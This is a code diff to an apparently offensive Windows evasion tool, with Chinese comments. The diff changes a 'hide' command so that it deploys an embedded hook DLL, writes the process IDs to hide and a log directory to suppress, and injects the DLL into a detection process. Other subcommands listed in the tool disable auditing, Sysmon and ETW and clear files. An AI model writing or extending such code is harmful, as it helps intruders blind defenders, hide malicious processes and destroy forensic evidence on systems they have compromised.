@@ -221,27 +221,24 @@ def cmd_clear():
             print(f"  [ok] 清理临时文件 {d}: {c} 个")
 
 
-def cmd_hide(pid):
-    """把 evasion_hook.dll 注入到「枚举方/检测方」进程，使其看不见 evasion_hook.ini 里配的目标 PID。
+def cmd_hide(pid, hide_pids="", logdir=""):
+    """把 evasion_hook.dll 注入到「枚举方/检测方」进程，使其看不见 INI 里配的 PID。
 
-    注意 pid 参数语义：这是**被注入的检测方进程 PID**，
-    而要隐藏的 PID 列表写在 evasion_hook.ini 的 [cfg] pids= 里。
+    pid 参数是**被注入的检测方进程 PID**；要隐藏的 PID 列表写在 evasion_hook.ini
+    的 [cfg] pids= 里（同目录读取，所以 INI 与释放后的 DLL 放在同一数据目录）。
     """
-    here = os.path.dirname(os.path.abspath(__file__))
-    hook_dll = os.path.join(here, "evasion_hook.dll")
-    if not os.path.exists(hook_dll):
-        print("[evasion] 缺 evasion_hook.dll（先编译 evasion_hook.c，见 README）")
-        print(f"  编译命令: cl /LD /O2 evasion_hook.c /link advapi32.lib user32.lib kernel32.lib")
-        print(f"  或 MinGW: gcc -shared -O2 evasion_hook.c -o evasion_hook.dll "
-              f"-ladvapi32 -luser32 -lkernel32")
+    import rt
+    hook_dll = rt.ensure_hook_dll_deployed()
+    if not hook_dll or not os.path.exists(hook_dll):
+        print("[evasion] 未找到内嵌 evasion_hook.dll（请先编译或重新打包）")
         return
-    ini = os.path.join(here, "evasion_hook.ini")
-    if not os.path.exists(ini):
-        print(f"[evasion] 缺 evasion_hook.ini，需要先写好要隐藏的 PID 列表，例如：")
-        print(f"  [cfg]")
-        print(f"  pids=1234,5678")
-        print(f"  logdir=C:\\path\\to\\对方日志目录")
-        return
+    ini = os.path.join(os.path.dirname(os.path.abspath(hook_dll)), "evasion_hook.ini")
+    if hide_pids or logdir or not os.path.exists(ini):
+        pids_clean = ",".join(p.strip() for p in str(hide_pids).replace("，", ",").split(",")
+                             if p.strip().isdigit())
+        with open(ini, "w", encoding="utf-8") as f:
+            f.write(f"[cfg]\npids={pids_clean}\nlogdir={logdir or ''}\n")
+        print(f"[evasion] 已写入 {ini}: pids={pids_clean} logdir={logdir or '(未设)'}")
     print(f"[evasion] 把 {os.path.basename(hook_dll)} 注入检测方进程 PID={pid}")
     try:
         import inject_shield
@@ -257,7 +254,10 @@ def main():
     sub = ap.add_subparsers(dest="cmd")
     for c in ("check", "logs", "disable-audit", "sysmon-off", "etw-off", "clear", "all"):
         sub.add_parser(c)
-    p = sub.add_parser("hide"); p.add_argument("pid", type=int)
+    p = sub.add_parser("hide")
+    p.add_argument("pid", type=int, help="检测方进程 PID（被注入方）")
+    p.add_argument("--pids", default="", help="要隐藏的 PID 列表，逗号分隔")
+    p.add_argument("--logdir", default="", help="要吞掉日志写入的目录路径（可选）")
     args = ap.parse_args()
     if args.cmd == "check":
         cmd_check()
@@ -272,7 +272,7 @@ def main():
     elif args.cmd == "clear":
         cmd_clear()
     elif args.cmd == "hide":
-        cmd_hide(args.pid)
+        cmd_hide(args.pid, args.pids, args.logdir)
     elif args.cmd == "all":
         cmd_disable_audit()
         cmd_sysmon_off()
